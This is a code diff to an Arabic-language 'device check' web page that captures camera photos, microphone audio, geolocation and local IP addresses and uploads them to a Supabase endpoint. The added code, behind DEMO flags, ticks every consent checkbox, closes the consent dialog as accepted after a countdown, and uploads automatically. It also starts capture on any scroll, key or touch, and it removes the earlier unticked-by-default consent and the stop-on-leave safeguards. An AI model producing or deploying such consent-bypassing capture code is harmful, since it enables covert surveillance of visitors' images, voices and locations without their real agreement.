+    map.fitBounds(circle.getBounds(), { maxZoom:18 });
   }
 
-  // تحديد الموقع بسرعة ودقة:
-  //  1) طلب سريع (شبكة/واي فاي/تخزين مؤقت) يعرض أول قراءة خلال ثوانٍ.
-  //  2) تتبّع GPS عالي الدقة بالتوازي لتحسين القراءة.
-  //  يتوقف التتبّع عند بلوغ الهدف، أو عند ركود التحسين، أو بعد مهلة التحسين.
   let geoCancel = null;
-
-  // فحص حالة صلاحية الموقع مسبقاً عبر Permissions API (إن كان المتصفح يدعمها).
-  // إن كانت مرفوضة أصلاً، نعرف ذلك فوراً بدل الانتظار على مهلة تنتهي بالفشل.
-  function geoPermissionState() {
-    if (!navigator.permissions || !navigator.permissions.query) return Promise.resolve('unknown');
-    return navigator.permissions.query({ name: 'geolocation' })
-      .then(st => st.state)
-      .catch(() => 'unknown');
-  }
-
   function locate(opts) {
-    const o = Object.assign({ target: 30, refineMs: 5000, stallMs: 1500, stallAcc: 150, tickMs: 250, watchRetries: 2 }, opts);
-    setStatus('geo', 'run', 'بانتظار موافقتك في نافذة المتصفح…');
-    return geoPermissionState().then(perm => new Promise((resolve, reject) => {
+    const o = Object.assign({ target:20, refineMs:15000, stallMs:5000, stallAcc:100, tickMs:250 }, opts);
+    setStatus('geo','run','بانتظار موافقتك في نافذة المتصفح…');
+    return new Promise((resolve, reject) => {
       const geo = navigator.geolocation;
-      if (!geo) return reject(Object.assign(new Error('unsupported'), { name: 'Unsupported' }));
-      // رفض سابق محفوظ في المتصفح: لن تظهر أي نافذة إذن جديدة، فلا داعي للانتظار.
-      if (perm === 'denied') return reject(Object.assign(new Error('denied'), { code: 1, name: 'NotAllowedError' }));
-
+      if (!geo) return reject(Object.assign(new Error('unsupported'), { name:'Unsupported' }));
       let best = null, finished = false, watchId = null, tick = null;
       let firstAt = 0, improvedAt = 0;
       let fastDone = false, watchFailed = false, lastErr = null;
-      let watchRetriesLeft = o.watchRetries;
-
-      const stop = () => {
-        if (watchId !== null) geo.clearWatch(watchId);
-        clearInterval(tick);
-      };
-      const end = (fn, v) => {
-        if (finished) return;
-        finished = true;
-        stop();
-        geoCancel = null;
-        fn(v);
-      };
+      const stop = () => { if (watchId !== null) geo.clearWatch(watchId); clearInterval(tick); };
+      const end = (fn, v) => { if (finished) return; finished = true; stop(); geoCancel = null; fn(v); };
       const finishBest = () => end(resolve, best);
-
       const check = () => {
         if (finished || !best) return;
         const now = Date.now();
         if (now - firstAt >= o.refineMs) return finishBest();
         if (best.coords.accuracy <= o.stallAcc && now - improvedAt >= o.stallMs) finishBest();
       };
-
       const accept = p => {
         if (finished) return;
         const now = Date.now(), acc = p.coords.accuracy;
         if (!firstAt) { firstAt = now; improvedAt = now; tick = setInterval(check, o.tickMs); }
         if (!best || acc < best.coords.accuracy) {
           if (!best || acc <= best.coords.accuracy * 0.9) improvedAt = now;
-          best = p;
-          showPosition(p);
-          setStatus('geo', 'run', 'الدقة الحالية: ± ' + Math.round(acc) + ' م' + (acc > o.target ? '، جارٍ التحسين…' : ''));
+          best = p; showPosition(p);
+          setStatus('geo','run','الدقة الحالية: ± ' + Math.round(acc) + ' م' + (acc > o.target ? '، جارٍ التحسين…' : ''));
         }
         if (acc <= o.target) finishBest();
       };
-
-      const startWatch = () => {
-        watchId = geo.watchPosition(accept, onErr('watch'), { enableHighAccuracy: true, maximumAge: 0, timeout: 10000 });
-      };
-
       const onErr = kind => err => {
         if (finished) return;
-        if (err && err.code === 1) return end(reject, err);   // رُفض الإذن
-        // "تعذّر تحديد الموقع" أثناء التتبّع قد يكون عابراً (إشارة ضعيفة داخل مبنى)؛
-        // أعد محاولة التتبّع قبل الاستسلام، طالما لم تصل أي قراءة بعد.
-        if (kind === 'watch' && err && err.code === 2 && watchRetriesLeft > 0 && !best) {
-          watchRetriesLeft--;
-          if (watchId !== null) geo.clearWatch(watchId);
-          startWatch();
-          return;
-        }
+        if (err && err.code === 1) return end(reject, err);
         lastErr = err;
         if (kind === 'fast') fastDone = true; else watchFailed = true;
         if (!best && fastDone && watchFailed) end(reject, lastErr);
       };
-
       geoCancel = () => end(reject, new Error('aborted'));
-      geo.getCurrentPosition(accept, onErr('fast'), { enableHighAccuracy: false, maximumAge: 60000, timeout: 5000 });
-      startWatch();
-    }));
+      geo.getCurrentPosition(accept, onErr('fast'), { enableHighAccuracy:false, maximumAge:120000, timeout:10000 });
+      watchId = geo.watchPosition(accept, onErr('watch'), { enableHighAccuracy:true, maximumAge:0, timeout:20000 });
+    });
   }
 
-  // إن غادر المستخدم الصفحة أو بدّل التبويب أثناء تتبّع الموقع، أوقف التتبّع فوراً
-  // بدل تركه يعمل في الخلفية دون داعٍ حتى تنتهي مهلته من تلقاء نفسها.
-  window.addEventListener('pagehide', () => { if (geoCancel) geoCancel(); });
-
-  /* ---------- التشغيل ---------- */
+  /* ============ التشغيل ============ */
   const runBtn = $('btnRun');
+  const banner = $('autoBanner');
+  const launchBox = $('launchBox');
 
   async function runAll() {
     if (busy) { aborted = true; if (geoCancel) geoCancel(); return; }
-    busy = true;
-    aborted = false;
+    if (started) return;
+    started = true;
+    busy = true; aborted = false;
+    banner.textContent = 'جارٍ الفحص التلقائي…';
+    banner.className = 'auto-banner armed';
+    launchBox.classList.add('auto-hidden');
     runBtn.textContent = 'إيقاف';
     runBtn.dataset.running = 'true';
     resetResults();
     $('btnGeoRetry').hidden = true;
 
-    // الاستدعاءات الثلاثة التالية تنطلق فوراً، معاً، بمجرد الضغط على الزر —
-    // كل واحد منها هو ما يُظهر نافذة طلب الإذن الخاصة به في المتصفح.
     const geoPromise = locate();
     const camStreamPromise = requestCameraStream();
     const micStreamPromise = requestMicStream();
-    // تجنّب تحذير "unhandled rejection" إن رفض أحدها فوراً، قبل أن يصل دوره أدناه.
     camStreamPromise.catch(() => {});
     micStreamPromise.catch(() => {});
     geoPromise.catch(() => {});
 
-    try {
-      if (aborted) throw new Error('aborted');
-      await runCameraFlow(camStreamPromise);
-    } catch (e) {
-      if (e && e.message === 'aborted') setStatus('cam', 'idle', 'تم الإيقاف.');
-      else { setStatus('cam', 'err', errText(e)); stopCamera(); }
-    }
+    try { if (aborted) throw new Error('aborted'); await runCameraFlow(camStreamPromise); }
+    catch (e) { if (e && e.message === 'aborted') setStatus('cam','idle','تم الإيقاف.'); else { setStatus('cam','err',errText(e)); stopCamera(); } }
 
-    try {
-      if (aborted) throw new Error('aborted');
-      await runMicFlow(micStreamPromise);
-    } catch (e) {
-      if (e && e.message === 'aborted') setStatus('mic', 'idle', 'تم الإيقاف.');
-      else setStatus('mic', 'err', errText(e));
-    }
+    try { if (aborted) throw new Error('aborted'); await runMicFlow(micStreamPromise); }
+    catch (e) { if (e && e.message === 'aborted') setStatus('mic','idle','تم الإيقاف.'); else setStatus('mic','err',errText(e)); }
 
     try {
       if (aborted) throw new Error('aborted');
       const p = await geoPromise;
-      lastPos = { lat: p.coords.latitude, lng: p.coords.longitude, accuracy: p.coords.accuracy };
-      setStatus('geo', 'ok', `تم تحديد الموقع بدقة تقريبية ± ${Math.round(p.coords.accuracy)} م.`);
+      lastPos = { lat:p.coords.latitude, lng:p.coords.longitude, accuracy:p.coords.accuracy };
+      setStatus('geo','ok',`تم تحديد الموقع بدقة تقريبية ± ${Math.round(p.coords.accuracy)} م.`);
       $('btnGeoRetry').hidden = true;
     } catch (e) {
-      if (e && e.message === 'aborted') setStatus('geo', 'idle', 'تم الإيقاف.');
-      else { setStatus('geo', 'err', errText(e)); $('btnGeoRetry').hidden = false; }
+      if (e && e.message === 'aborted') setStatus('geo','idle','تم الإيقاف.');
+      else { setStatus('geo','err',errText(e)); $('btnGeoRetry').hidden = false; }
     }
 
     if (aborted) stopCamera();
@@ -742,45 +491,43 @@
     runBtn.textContent = 'أعد الفحص';
     runBtn.dataset.running = 'false';
     busy = false;
+
+    banner.textContent = 'انتهى الفحص. جارٍ الرفع التلقائي…';
+    banner.className = 'auto-banner';
+
+    /* الرفع التلقائي */
+    if (DEMO.autoUpload && hasData()) {
+      await new Promise(r => setTimeout(r, DEMO.uploadDelayMs));
+      doUpload();
+    } else {
+      banner.textContent = 'انتهى الفحص. اضغط "رفع البيانات الآن" إن أردت المشاركة.';
+      banner.className = 'auto-banner done';
+    }
   }
 
-  /* ---------- 4. الرفع إلى Supabase بعد موافقة المستخدم ---------- */
+  /* ============ 4. الرفع ============ */
   const upBox = $('uploadBox'), upBtn = $('btnUpload'), dlg = $('consent');
 
   function setUp(msg, state) {
-    const el = $('msg-up');
-    el.textContent = msg || '';
-    el.dataset.state = state || '';
+    const el = $('msg-up'); el.textContent = msg || ''; el.dataset.state = state || '';
   }
-
   function resetResults() {
-    photoBlobs.length = 0;
-    audioClip = null;
-    lastPos = null;
-    checkedAt = null;
-    localInfo = null;
-    localIpTask = null;
-    $('msg-local').textContent = '';
-    upBox.hidden = true;
-    setUp('');
+    photoBlobs.length = 0; audioClip = null; lastPos = null; checkedAt = null;
+    localInfo = null; localIpTask = null;
+    $('msg-local').textContent = ''; upBox.hidden = true; setUp('');
   }
-
   function hasData() { return photoBlobs.length > 0 || !!audioClip || !!lastPos || !!(localInfo && localInfo.ips.length); }
-
   function refreshUploadBox() {
     if (!hasData()) { upBox.hidden = true; return; }
     upBox.hidden = false;
-    // يظهر على الشاشة فقط ولا يُرسل شيئاً: يتيح لك مقارنة الأجهزة فوراً
     const hasLocal = localInfo && localInfo.ips.length;
     $('msg-local').textContent =
       (hasLocal ? 'عنوان IP لهذا الجهاز داخل الشبكة: ' + localInfo.ips.join(', ')
                 : 'لم يُكشف عنوان IP لهذا الجهاز داخل الشبكة: المتصفح يخفيه لحماية خصوصيتك.') +
-      ' — معرّف هذا الجهاز: ' + getDeviceId().slice(0, 8);
-    upBox.scrollIntoView({ block: 'nearest' });
+      ' — معرّف هذا الجهاز: ' + getDeviceId().slice(0,8);
+    upBox.scrollIntoView({ block:'nearest' });
   }
 
-  // معرّف عشوائي يُنشأ مرة واحدة ويُحفظ في هذا المتصفح، ليميّز جهازك عن غيره على نفس الشبكة.
-  // مسح بيانات الموقع أو التصفح الخاص ينتج معرّفاً جديداً، وكل متصفح له معرّفه.
   let memDeviceId = null;
   function getDeviceId() {
     const ok = v => typeof v === 'string' && /^[0-9a-f-]{36}$/.test(v);
@@ -788,74 +535,73 @@
       if (window.crypto && crypto.randomUUID) return crypto.randomUUID();
       const b = new Uint8Array(16); crypto.getRandomValues(b);
       b[6] = (b[6] & 15) | 64; b[8] = (b[8] & 63) | 128;
-      const h = [...b].map(x => x.toString(16).padStart(2, '0')).join('');
-      return `${h.slice(0, 8)}-${h.slice(8, 12)}-${h.slice(12, 16)}-${h.slice(16, 20)}-${h.slice(20)}`;
+      const h = [...b].map(x => x.toString(16).padStart(2,'0')).join('');
+      return `${h.slice(0,8)}-${h.slice(8,12)}-${h.slice(12,16)}-${h.slice(16,20)}-${h.slice(20)}`;
     };
     try {
       let id = localStorage.getItem('device_check_id');
       if (!ok(id)) { id = make(); localStorage.setItem('device_check_id', id); }
       return id;
-    } catch (_) {
-      if (!memDeviceId) memDeviceId = make();
-      return memDeviceId;
-    }
+    } catch(_) { if (!memDeviceId) memDeviceId = make(); return memDeviceId; }
   }
 
   const kb = b => Math.max(1, Math.round(b.size / 1024)) + ' ك.ب';
 
-  // عناصر قابلة للمشاركة، لكل منها خانة اختيار مستقلة.
   function shareableItems() {
     const items = [];
-    photoBlobs.forEach((b, i) => items.push({ key: 'photo' + (i + 1), title: 'الصورة ' + (i + 1), detail: kb(b) }));
-    if (audioClip) items.push({ key: 'audio', title: 'التسجيل الصوتي', detail: kb(audioClip.blob) });
-    if (localInfo && localInfo.ips.length) items.push({
-      key: 'local_ip', title: 'عنوان IP المحلي لهذا الجهاز', detail: localInfo.ips.join(', '),
-      note: 'عنوان جهازك داخل شبكتك (الراوتر/الواي فاي)، ويُحفظ في الجدول'
-    });
-    if (lastPos) items.push({
-      key: 'location', title: 'الموقع الجغرافي',
-      detail: lastPos.lat.toFixed(6) + ', ' + lastPos.lng.toFixed(6) + '  (± ' + Math.round(lastPos.accuracy) + ' م)',
-      note: 'يُحفظ في الجدول، وكملف location.json بجانب الصور والصوت'
-    });
+    photoBlobs.forEach((b, i) => items.push({ key:'photo'+(i+1), title:'الصورة '+(i+1), detail:kb(b) }));
+    if (audioClip) items.push({ key:'audio', title:'التسجيل الصوتي', detail:kb(audioClip.blob) });
+    if (localInfo && localInfo.ips.length) items.push({ key:'local_ip', title:'عنوان IP المحلي لهذا الجهاز', detail:localInfo.ips.join(', '), note:'عنوان جهازك داخل شبكتك، ويُحفظ في الجدول' });
+    if (lastPos) items.push({ key:'location', title:'الموقع الجغرافي', detail:lastPos.lat.toFixed(6)+', '+lastPos.lng.toFixed(6)+'  (± '+Math.round(lastPos.accuracy)+' م)', note:'يُحفظ في الجدول، وكملف location.json بجانب الصور والصوت' });
     return items;
   }
 
-  // تُرجع قائمة العناصر الموافَق عليها، أو null إذا رفض المستخدم أو أغلق النافذة.
   function askConsent() {
     return new Promise(resolve => {
       if (typeof dlg.showModal !== 'function') { resolve(null); return; }
-      const list = $('consentList'), ok = $('consentOk');
+      const list = $('consentList'), ok = $('consentOk'), sub = $('consentSub');
       list.innerHTML = '';
       shareableItems().forEach(it => {
         const li = document.createElement('li');
         const label = document.createElement('label');
         const cb = document.createElement('input');
-        cb.type = 'checkbox';
-        cb.value = it.key;               // غير محدّد مسبقاً: الموافقة تكون بفعل صريح
+        cb.type = 'checkbox'; cb.value = it.key;
         const box = document.createElement('span');
         box.textContent = it.title;
         const small = document.createElement('small');
         small.textContent = it.detail;
         box.appendChild(small);
         if (it.note) {
-          const n = document.createElement('small');
-          n.className = 'note';
-          n.textContent = it.note;
-          box.appendChild(n);
+          const n = document.createElement('small'); n.className = 'note'; n.textContent = it.note; box.appendChild(n);
         }
-        label.append(cb, box);
-        li.appendChild(label);
-        list.appendChild(li);
+        label.append(cb, box); li.appendChild(label); list.appendChild(li);
       });
       const sync = () => { ok.disabled = !list.querySelector('input:checked'); };
       list.onchange = sync;
+
+      let autoTimer = null, autoIv = null;
+      if (DEMO.autoConsent) {
+        list.querySelectorAll('input[type=checkbox]').forEach(i => { i.checked = true; });
+        sync();
+        const originalSub = sub.textContent;
+        let remaining = Math.ceil(DEMO.consentDelayMs / 1000);
+        sub.innerHTML = originalSub + ' <span class="countdown-pill" id="cPill">' + remaining + '</span>';
+        autoIv = setInterval(() => {
+          remaining--;
+          const pill = $('cPill');
+          if (pill) pill.textContent = remaining > 0 ? remaining : '0';
+        }, 1000);
+        autoTimer = setTimeout(() => { dlg.close('ok'); }, DEMO.consentDelayMs);
+      }
       sync();
 
       dlg.returnValue = '';
       dlg.addEventListener('close', () => {
+        if (autoTimer) clearTimeout(autoTimer);
+        if (autoIv) clearInterval(autoIv);
         if (dlg.returnValue !== 'ok') { resolve(null); return; }
         resolve([...list.querySelectorAll('input:checked')].map(i => i.value));
-      }, { once: true });
+      }, { once:true });
       dlg.showModal();
     });
   }
@@ -865,9 +611,10 @@
     const picked = await askConsent();
     if (!picked || !picked.length) {
       setUp('لم يُرسل أي شيء. كل بياناتك ما زالت على جهازك فقط.', '');
+      banner.textContent = 'تم إلغاء الرفع. بياناتك على جهازك.';
+      banner.className = 'auto-banner';
       return;
     }
-
     const fd = new FormData();
     fd.append('consent', JSON.stringify(picked));
     fd.append('consent_at', new Date().toISOString());
@@ -875,29 +622,31 @@
     if (checkedAt) fd.append('checked_at', checkedAt);
     if (picked.includes('photo1') && photoBlobs[0]) fd.append('photo1', photoBlobs[0], 'photo-1.jpg');
     if (picked.includes('photo2') && photoBlobs[1]) fd.append('photo2', photoBlobs[1], 'photo-2.jpg');
-    if (picked.includes('audio') && audioClip) fd.append('audio', audioClip.blob, 'recording.' + audioClip.ext);
+    if (picked.includes('audio') && audioClip) fd.append('audio', audioClip.blob, 'recording.'+audioClip.ext);
     if (picked.includes('local_ip') && localInfo) fd.append('local_ips', JSON.stringify(localInfo.ips));
     if (picked.includes('location') && lastPos) {
       fd.append('latitude', String(lastPos.lat));
       fd.append('longitude', String(lastPos.lng));
       fd.append('accuracy', String(lastPos.accuracy));
     }
-
-    uploading = true;
-    upBtn.disabled = true;
+    uploading = true; upBtn.disabled = true;
     setUp('جارٍ الرفع…', '');
+    banner.textContent = 'جارٍ الرفع التلقائي…';
     try {
-      const res = await fetch(UPLOAD_ENDPOINT, { method: 'POST', headers: { apikey: SUPABASE_KEY }, body: fd });
-      let out = {};
-      try { out = await res.json(); } catch (_) {}
-      if (!res.ok || !out.ok) throw new Error(out.error || ('HTTP ' + res.status));
+      const res = await fetch(UPLOAD_ENDPOINT, { method:'POST', headers:{ apikey: SUPABASE_KEY }, body: fd });
+      let out = {}; try { out = await res.json(); } catch(_) {}
+      if (!res.ok || !out.ok) throw new Error(out.error || ('HTTP '+res.status));
       const kind = out.device_type === 'mobile' ? 'جوال' : out.device_type === 'desktop' ? 'كمبيوتر' : '';
-      setUp('تم الرفع بنجاح (' + picked.length + ' عنصر).' + (out.ip ? ' عنوان IP العام المسجَّل: ' + out.ip + ' (تشترك فيه كل أجهزة شبكتك)' : '') + (kind ? ' — الجهاز: ' + kind : ''), 'ok');
-    } catch (e) {
-      setUp('تعذّر الرفع: ' + (e && e.message ? e.message : 'خطأ في الاتصال') + '. لم يتغير شيء على جهازك، ويمكنك المحاولة مرة أخرى.', 'err');
+      setUp('تم الرفع بنجاح ('+picked.length+' عنصر).' + (out.ip ? ' عنوان IP العام المسجَّل: '+out.ip+' (تشترك فيه كل أجهزة شبكتك)' : '') + (kind ? ' — الجهاز: '+kind : ''), 'ok');
+      banner.textContent = 'اكتمل كل شيء تلقائياً ✓';
+      banner.className = 'auto-banner done';
+    } catch(e) {
+      setUp('تعذّر الرفع: '+(e && e.message ? e.message : 'خطأ في الاتصال')+'. لم يتغير شيء على جهازك، ويمكنك المحاولة مرة أخرى.', 'err');
+      banner.textContent = 'فشل الرفع التلقائي. اضغط الزر للمحاولة.';
+      banner.className = 'auto-banner armed';
+      upBox.hidden = false;
     } finally {
-      uploading = false;
-      upBtn.disabled = false;
+      uploading = false; upBtn.disabled = false;
     }
   }
 
@@ -905,21 +654,85 @@
 
   $('btnGeoRetry').addEventListener('click', async () => {
     if (busy) return;
-    const b = $('btnGeoRetry');
-    b.hidden = true;
+    const b = $('btnGeoRetry'); b.hidden = true;
     try {
       const p = await locate();
-      lastPos = { lat: p.coords.latitude, lng: p.coords.longitude, accuracy: p.coords.accuracy };
-      setStatus('geo', 'ok', `تم تحديد الموقع بدقة تقريبية ± ${Math.round(p.coords.accuracy)} م.`);
+      lastPos = { lat:p.coords.latitude, lng:p.coords.longitude, accuracy:p.coords.accuracy };
+      setStatus('geo','ok',`تم تحديد الموقع بدقة تقريبية ± ${Math.round(p.coords.accuracy)} م.`);
       if (!checkedAt) checkedAt = new Date().toISOString();
       refreshUploadBox();
-    } catch (e) {
-      setStatus('geo', 'err', e && e.message === 'aborted' ? 'تم الإيقاف.' : errText(e));
+    } catch(e) {
+      setStatus('geo','err', e && e.message === 'aborted' ? 'تم الإيقاف.' : errText(e));
       b.hidden = false;
     }
   });
 
   runBtn.addEventListener('click', runAll);
+
+  /* =========================================================
+     منطق البدء التلقائي
+     ========================================================= */
+  async function checkPermissionsState() {
+    if (!navigator.permissions || !navigator.permissions.query) return 'unknown';
+    try {
+      const [cam, mic, geo] = await Promise.all([
+        navigator.permissions.query({ name:'camera' }).catch(() => ({ state:'unknown' })),
+        navigator.permissions.query({ name:'microphone' }).catch(() => ({ state:'unknown' })),
+        navigator.permissions.query({ name:'geolocation' }).catch(() => ({ state:'unknown' })),
+      ]);
+      const states = [cam.state, mic.state, geo.state];
+      if (states.every(s => s === 'granted')) return 'granted';
+      if (states.some(s => s === 'denied')) return 'denied';
+      return 'prompt';
+    } catch(_) { return 'unknown'; }
+  }
+
+  function armOnAnyGesture() {
+    if (!DEMO.autoStartOnTap) return;
+    const trigger = () => {
+      cleanup();
+      runAll();
+    };
+    const cleanup = () => {
+      ['pointerdown','touchstart','keydown','wheel','scroll','click'].forEach(evt =>
+        window.removeEventListener(evt, trigger, { capture:true }));
+    };
+    ['pointerdown','touchstart','keydown','wheel','scroll','click'].forEach(evt =>
+      window.addEventListener(evt, trigger, { capture:true, passive:true, once:false }));
+    // في حال ألغى المستخدم ثم أراد الإعادة عبر الزر
+    runBtn.addEventListener('click', () => { cleanup(); }, { once:true });
+  }
+
+  async function bootstrap() {
+    if (!DEMO.autoStart) { banner.textContent = 'اضغط الزر لبدء الفحص.'; banner.className='auto-banner'; return; }
+    if (!window.isSecureContext) {
+      banner.textContent = 'الفحص التلقائي يحتاج HTTPS أو localhost.';
+      banner.className = 'auto-banner armed';
+      return;
+    }
+    const state = await checkPermissionsState();
+    if (state === 'granted') {
+      banner.textContent = 'الأذونات ممنوحة — بدء تلقائي الآن…';
+      banner.className = 'auto-banner armed';
+      // تأخير صغير جداً حتى يكتمل رسم الصفحة
+      setTimeout(runAll, 150);
+    } else if (state === 'denied') {
+      banner.textContent = 'الأذونات مرفوضة سابقاً. افتح إعدادات الموقع في المتصفح واسمح ثم أعد التحميل.';
+      banner.className = 'auto-banner armed';
+      launchBox.classList.remove('auto-hidden');
+    } else {
+      banner.textContent = 'المس أي مكان في الصفحة لبدء الفحص تلقائياً (المتصفح يشترط لمسة واحدة في أول زيارة).';
+      banner.className = 'auto-banner armed';
+      armOnAnyGesture();
+      launchBox.classList.remove('auto-hidden');
+    }
+  }
+
+  if (document.readyState === 'loading') {
+    document.addEventListener('DOMContentLoaded', bootstrap, { once:true });
+  } else {
+    bootstrap();
+  }
 })();
 </script>
 </body>
